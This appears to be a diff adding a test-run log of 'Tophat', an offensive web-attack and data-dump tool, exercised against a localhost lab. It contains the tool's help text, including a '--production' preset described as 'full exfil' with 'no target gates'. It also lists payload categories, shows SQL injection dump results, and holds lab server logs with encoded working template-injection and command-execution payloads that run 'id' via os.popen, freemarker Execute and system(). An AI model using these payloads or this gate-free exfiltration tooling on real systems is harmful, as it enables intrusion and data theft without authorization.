@@ -1,0 +1,326 @@
+========== Tophat VM/runtime test 2026-11-28T18:01:41Z UTC ==========
+Lab: http://127.0.0.1:48777/sql?id=1
+
+========== 1) -help (full) ==========
+
+Tophat · @dntaskmehow — inspect · extract · dump
+
+Payloads live in payload_db/ (copied from master/0DPayloads — originals never 
+moved).
+
+USAGE:
+  tophat.py -u URL --category lfi_traversal
+  tophat.py -u URL --json-login --json-key username
+  tophat.py -u URL --tui
+  tophat.py --sync-payloads
+
+JSON login API:
+  --json-login  POST application/json (username/password template)
+  --json-key    Field to inject (default username)
+  --json-template  Inline JSON template string
+  --tables / --columns / --dump  Native dump phases (BEUSTQ + TophatExtract) 
+after SQLi hit
+
+FLAGS (highlights):
+  -u / --url Target URL
+  -p / --proxy MITM proxy http://127.0.0.1:8080
+  --category Attack type (or pick in --tui)
+  --param Injection param name (default q)
+  --method GET or POST
+  --tables / --columns / --dump  Native dump model after JSON SQLi hit
+  --shark  Pivot categories/methods; native dump; plaintext in --dump-dir
+  --dump-dir  Plaintext evidence (default ./tophat_shark_dump)
+  --production  Audit + conservative limits + full exfil preset (no target 
+gates)
+  --exfil-full  BEUSTQ + extract native dump (dbs/tables/columns/rows) in one 
+pass
+  -help This screen
+
+
+========== 2) --list-categories (head) ==========
+cmdi_quote_wrap: 250
+deser_rce: 250
+fileupload_rce: 250
+jndi_inject: 250
+json_injection_lite: 24
+lfi_traversal: 250
+sqli_hint: 250
+ssrf_cloud: 250
+ssti_el: 250
+ssti_math: 250
+xxe_probe: 250
+years23_26_cmdi: 12
+years23_26_deser_probe: 6
+years23_26_fileupload: 3
+years23_26_graphql: 9
+years23_26_jndi_probe: 6
+years23_26_jwt: 9
+years23_26_lfi: 9
+years23_26_prompt_probe: 3
+years23_26_sqli: 15
+years23_26_ssrf: 18
+years23_26_ssti: 12
+years23_26_xss: 12
+years23_26_xxe: 6
+... (truncated in section 2 only; full list in sqlite)
+
+========== 3) category sqli_hint --max 12 --stop-on-hit -v ==========
+╭───────────────────────────────── dashboard ──────────────────────────────────╮
+│             Tophat  ·  @dntaskmehow  ·  inspect · extract · dump             │
+╰────────────────────────── authorized targets only ───────────────────────────╯
+SQLI-001 conf=0.90 200 42ms ● sql error leak
+done: 1 fired, 1 hits · inspect → /tmp/tophat_vm_test_evidence/run1 · 
+@dntaskmehow
+exit=0
+
+========== 4) --exfil-full (native dump) ==========
+exfil-full: dump_ok=True beustq=True → /tmp/tophat_vm_test_evidence/exfil · 
+@dntaskmehow
+exit=0
+
+========== 5) --production preset ==========
+exfil-full: dump_ok=True beustq=True → /tmp/tophat_vm_test_evidence/prod · 
+@dntaskmehow
+exit=0
+
+========== 6) json-login json_injection_lite --max 6 ==========
+╭───────────────────────────────── dashboard ──────────────────────────────────╮
+│             Tophat  ·  @dntaskmehow  ·  inspect · extract · dump             │
+╰────────────────────────── authorized targets only ───────────────────────────╯
+SQLI-002 conf=0.00 HIT=False boolean true=200:58:6cfce7bb7e51117a 
+false=200:58:6cfce7bb7e51117a base=200:58:6cfce7bb7e51117a [200] bool_false
+SQLI-004 conf=0.00 HIT=False boolean true=200:58:6cfce7bb7e51117a 
+false=200:58:6cfce7bb7e51117a base=200:58:6cfce7bb7e51117a [200] num_false
+SQLI-005 conf=0.00 HIT=False no signal [200] quote_break
+SQLI-006 conf=0.00 HIT=False no signal [200] dquote_break
+exit=1
+
+========== 7) --shark --max 15 ==========
+shark plaintext → /tmp/tophat_vm_test_evidence/shark
+shark: bites=0 dump_ok=False → /tmp/tophat_vm_test_evidence/shark
+exit=1
+
+========== Evidence tree ==========
+/tmp/tophat_vm_test_evidence/exfil/AUDIT.jsonl
+/tmp/tophat_vm_test_evidence/exfil/EVIDENCE_INDEX.json
+/tmp/tophat_vm_test_evidence/exfil/EXFIL_SUMMARY.txt
+/tmp/tophat_vm_test_evidence/exfil/extract/BEUSTQ_databases.txt
+/tmp/tophat_vm_test_evidence/exfil/extract/BEUSTQ_dumpable.txt
+/tmp/tophat_vm_test_evidence/exfil/extract/BEUSTQ_report.json
+/tmp/tophat_vm_test_evidence/exfil/extract/TOPHAT_columns.txt
+/tmp/tophat_vm_test_evidence/exfil/extract/TOPHAT_extract_report.json
+/tmp/tophat_vm_test_evidence/exfil/extract/TOPHAT_rows_plaintext.txt
+/tmp/tophat_vm_test_evidence/exfil/extract/TOPHAT_tables.txt
+/tmp/tophat_vm_test_evidence/exfil/INSPECT_SUMMARY.txt
+/tmp/tophat_vm_test_evidence/exfil/TOPHAT_dump_manifest.txt
+/tmp/tophat_vm_test_evidence/exfil/TOPHAT_DUMP_SUMMARY.txt
+/tmp/tophat_vm_test_evidence/exfil/TOPHAT_MERGED_PLAINTEXT.txt
+/tmp/tophat_vm_test_evidence/prod/AUDIT.jsonl
+/tmp/tophat_vm_test_evidence/prod/EVIDENCE_INDEX.json
+/tmp/tophat_vm_test_evidence/prod/EXFIL_SUMMARY.txt
+/tmp/tophat_vm_test_evidence/prod/extract/BEUSTQ_databases.txt
+/tmp/tophat_vm_test_evidence/prod/extract/BEUSTQ_dumpable.txt
+/tmp/tophat_vm_test_evidence/prod/extract/BEUSTQ_report.json
+/tmp/tophat_vm_test_evidence/prod/extract/TOPHAT_columns.txt
+/tmp/tophat_vm_test_evidence/prod/extract/TOPHAT_extract_report.json
+/tmp/tophat_vm_test_evidence/prod/extract/TOPHAT_rows_plaintext.txt
+/tmp/tophat_vm_test_evidence/prod/extract/TOPHAT_tables.txt
+/tmp/tophat_vm_test_evidence/prod/INSPECT_SUMMARY.txt
+/tmp/tophat_vm_test_evidence/prod/TOPHAT_dump_manifest.txt
+/tmp/tophat_vm_test_evidence/prod/TOPHAT_DUMP_SUMMARY.txt
+/tmp/tophat_vm_test_evidence/prod/TOPHAT_MERGED_PLAINTEXT.txt
+/tmp/tophat_vm_test_evidence/run1/AUDIT.jsonl
+/tmp/tophat_vm_test_evidence/run1/EVIDENCE_INDEX.json
+/tmp/tophat_vm_test_evidence/run1/extract/TOPHAT_columns.txt
+/tmp/tophat_vm_test_evidence/run1/extract/TOPHAT_extract_report.json
+/tmp/tophat_vm_test_evidence/run1/extract/TOPHAT_rows_plaintext.txt
+/tmp/tophat_vm_test_evidence/run1/extract/TOPHAT_tables.txt
+/tmp/tophat_vm_test_evidence/run1/hits/SQLI-001.json
+/tmp/tophat_vm_test_evidence/run1/INSPECT_SUMMARY.txt
+/tmp/tophat_vm_test_evidence/run1/responses/SQLI-001.txt
+/tmp/tophat_vm_test_evidence/shark/shark_probe_log.txt
+
+========== Sample artifacts ==========
+--- /tmp/tophat_vm_test_evidence/exfil/TOPHAT_MERGED_PLAINTEXT.txt ---
+@dntaskmehow · Tophat native dump model (no external sqlmap)
+=== dbs ok=True === ~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+=== tables ok=False === 0 tables
+=== columns ok=False === 0 columns
+=== dump ok=True === 0 row blobs
+=== TophatExtract ok=False === tables=0 rows=0
+
+--- BEUSTQ JSON ---
+{
+  "dbms": "sqlite",
+  "databases": [
+    "~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~"
+  ],
+  "tables": {},
+  "columns": {},
+  "rows": {},
+  "techniques_used": [
+    "B"
+  ],
+  "dumpable": true,
+  "notes": [
+    "boolean blind: current db"
+  ]
+}
+
+--- Extract notes ---
+
+--- /tmp/tophat_vm_test_evidence/exfil/AUDIT.jsonl ---
+{"ts": "2026-11-28T18:01:42Z", "event": "run_config", "detail": {"url": "http://127.0.0.1:48777/sql?id=1", "production": false, "exfil_full": true, "max": 25, "rps": 2.0, "category": ""}, "attribution": "@dntaskmehow"}
+{"ts": "2026-11-28T18:01:42Z", "event": "exfil_start", "detail": {"url": "http://127.0.0.1:48777/sql?id=1", "param": "id", "method": "GET", "dbms": "sqlite"}, "attribution": "@dntaskmehow"}
+{"ts": "2026-11-28T18:01:42Z", "event": "tophat_dump_done", "detail": {"ok": true, "phases": 5, "plaintext": 2}, "attribution": "@dntaskmehow"}
+
+--- /tmp/tophat_vm_test_evidence/exfil/EXFIL_SUMMARY.txt ---
+@dntaskmehow · Tophat exfil (native dump model)
+url=http://127.0.0.1:48777/sql?id=1
+dump_ok=True
+beustq_dumpable=True
+extract_ran=True
+phases: dbs, tables, columns, dump, TophatExtract
+--- /tmp/tophat_vm_test_evidence/prod/AUDIT.jsonl ---
+{"ts": "2026-11-28T18:01:43Z", "event": "run_config", "detail": {"url": "http://127.0.0.1:48777/sql?id=1", "production": true, "exfil_full": true, "max": 25, "rps": 2.0, "category": ""}, "attribution": "@dntaskmehow"}
+{"ts": "2026-11-28T18:01:43Z", "event": "exfil_start", "detail": {"url": "http://127.0.0.1:48777/sql?id=1", "param": "id", "method": "GET", "dbms": "sqlite"}, "attribution": "@dntaskmehow"}
+{"ts": "2026-11-28T18:01:43Z", "event": "tophat_dump_done", "detail": {"ok": true, "phases": 5, "plaintext": 2}, "attribution": "@dntaskmehow"}
+
+--- /tmp/tophat_vm_test_evidence/exfil/TOPHAT_MERGED_PLAINTEXT.txt ---
+@dntaskmehow · Tophat native dump model (no external sqlmap)
+=== dbs ok=True === ~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+=== tables ok=False === 0 tables
+=== columns ok=False === 0 columns
+=== dump ok=True === 0 row blobs
+=== TophatExtract ok=False === tables=0 rows=0
+
+--- BEUSTQ JSON ---
+{
+  "dbms": "sqlite",
+  "databases": [
+    "~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~"
+  ],
+  "tables": {},
+  "columns": {},
+  "rows": {},
+  "techniques_used": [
+    "B"
+  ],
+  "dumpable": true,
+  "notes": [
+    "boolean blind: current db"
+  ]
+}
+
+--- Extract notes ---
+
+--- /tmp/tophat_vm_test_evidence/exfil/TOPHAT_DUMP_SUMMARY.txt ---
+dbs: ok=True ~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+tables: ok=False 0 tables
+columns: ok=False 0 columns
+dump: ok=True 0 row blobs
+TophatExtract: ok=False tables=0 rows=0
+
+overall_ok=True
+
+--- /tmp/tophat_vm_test_evidence/exfil/TOPHAT_dump_manifest.txt ---
+engine=TophatDumpModel
+phases=dbs,tables,columns,dump,TophatExtract
+ok=True
+
+--- /tmp/tophat_vm_test_evidence/exfil/extract/TOPHAT_rows_plaintext.txt ---
+(none)
+--- /tmp/tophat_vm_test_evidence/exfil/extract/TOPHAT_tables.txt ---
+(none)
+--- /tmp/tophat_vm_test_evidence/exfil/extract/TOPHAT_columns.txt ---
+(none)
+--- /tmp/tophat_vm_test_evidence/exfil/extract/BEUSTQ_databases.txt ---
+~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+--- /tmp/tophat_vm_test_evidence/exfil/extract/BEUSTQ_dumpable.txt ---
+DUMPABLE=yes
+
+--- /tmp/tophat_vm_test_evidence/prod/TOPHAT_MERGED_PLAINTEXT.txt ---
+@dntaskmehow · Tophat native dump model (no external sqlmap)
+=== dbs ok=True === ~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+=== tables ok=False === 0 tables
+=== columns ok=False === 0 columns
+=== dump ok=True === 0 row blobs
+=== TophatExtract ok=False === tables=0 rows=0
+
+--- BEUSTQ JSON ---
+{
+  "dbms": "sqlite",
+  "databases": [
+    "~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~"
+  ],
+  "tables": {},
+  "columns": {},
+  "rows": {},
+  "techniques_used": [
+    "B"
+  ],
+  "dumpable": true,
+  "notes": [
+    "boolean blind: current db"
+  ]
+}
+
+--- Extract notes ---
+
+--- /tmp/tophat_vm_test_evidence/prod/TOPHAT_DUMP_SUMMARY.txt ---
+dbs: ok=True ~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+tables: ok=False 0 tables
+columns: ok=False 0 columns
+dump: ok=True 0 row blobs
+TophatExtract: ok=False tables=0 rows=0
+
+overall_ok=True
+
+--- /tmp/tophat_vm_test_evidence/prod/TOPHAT_dump_manifest.txt ---
+engine=TophatDumpModel
+phases=dbs,tables,columns,dump,TophatExtract
+ok=True
+
+--- /tmp/tophat_vm_test_evidence/prod/extract/TOPHAT_rows_plaintext.txt ---
+(none)
+
+========== 8) --shark extended (max 35, sqli URL) ==========
+shark plaintext → /tmp/tophat_vm_test_evidence/shark2
+shark: bites=0 dump_ok=False → /tmp/tophat_vm_test_evidence/shark2
+exit=1
+
+========== run1 hit response excerpt ==========
+{"ok": false, "error": "unrecognized token: \"' AND 1=1 -- -&seq=030000\"", "driver": "sqlite"}
+========== Lab server (tmux tail) ==========
+[lab] 127.0.0.1 "GET /sql?id=%7B7%2A7%7D HTTP/1.1" 200 -
+[lab] 127.0.0.1 "GET /sql?id=%5B%5B7%2A7%5D%5D HTTP/1.1" 200 -
+[lab] 127.0.0.1 "GET /sql?id=%23set%28%24x%3D7%2A7%29%24x HTTP/1.1" 200 -
+[lab] 127.0.0.1 "GET /sql?id=%3C%23assign+x%3D7%2A7%3E%24%7Bx%7D HTTP/1.1" 200 -
+[lab] 127.0.0.1 "GET /sql?id=%7B%7B%5B7%2A7%5D%7D%7D HTTP/1.1" 200 -
+[lab] 127.0.0.1 "GET /sql?id=%24%7B%7B%3C%25%5B%25%27%22%7D%7D%25%5C.+ HTTP/1.1"
+ 200 -
+[lab] 127.0.0.1 "GET /sql?id=%7B%7Bcycler.__init__.__globals__.os.popen%28%27id%
+27%29.read%28%29%7D%7D HTTP/1.1" 200 -
+[lab] 127.0.0.1 "GET /sql?id=%7B%7B%5B%27id%27%5D%7Cfilter%28%27system%27%29%7D%
+7D HTTP/1.1" 200 -
+[lab] 127.0.0.1 "GET /sql?id=%24%7B%22freemarker.template.utility.Execute%22%3Fn
+ew%28%29%28%22id%22%29%7D HTTP/1.1" 200 -
+[lab] 127.0.0.1 "GET /sql?id=%3C%25%3D+system%28%27id%27%29+%25%3E HTTP/1.1" 200
+ -
+[lab] 127.0.0.1 "GET /sql?id=%7B%7B7%2A7%7D%7D HTTP/1.1" 200 -
+[lab] 127.0.0.1 "GET /sql?id=%7B%7B7%2A%277%27%7D%7D HTTP/1.1" 200 -
+[lab] 127.0.0.1 "GET /sql?id=%24%7B7%2A7%7D HTTP/1.1" 200 -
+[lab] 127.0.0.1 "GET /sql?id=%24%7B7%2A7%7D HTTP/1.1" 200 -
+[lab] 127.0.0.1 "GET /sql?id=%2524%257B7%252A7%257D HTTP/1.1" 200 -
+[lab] 127.0.0.1 "GET /sql?id=%24%7B7%2A7%7D%24%7B%3A-probe%7D HTTP/1.1" 200 -
+[lab] 127.0.0.1 "GET /sql?id=%24%7B7%2A7%7D HTTP/1.1" 200 -
+[lab] 127.0.0.1 "GET /sql?id=%2524%257B7%252A7%257D HTTP/1.1" 200 -
+[lab] 127.0.0.1 "GET /sql?id=%24%7B7%2A7%7D%24%7B%3A-probe%7D HTTP/1.1" 200 -
+[lab] 127.0.0.1 "GET /sql?id=%24%7B7%2A7%7D HTTP/1.1" 200 -
+[lab] 127.0.0.1 "GET /sql?id=%2524%257B7%252A7%257D HTTP/1.1" 200 -
+[lab] 127.0.0.1 "GET /sql?id=%24%7B7%2A7%7D%24%7B%3A-probe%7D HTTP/1.1" 200 -
+[lab] 127.0.0.1 "GET /sql?id=%23%7B7%2A7%7D HTTP/1.1" 200 -
+[lab] 127.0.0.1 "GET /sql?id=%2523%257B7%252A7%257D HTTP/1.1" 200 -
+[lab] 127.0.0.1 "GET /sql?id=%2523%257B7%252A7%257D%26%26echo%2Brce_canary_7f3a
+HTTP/1.1" 200 -
+
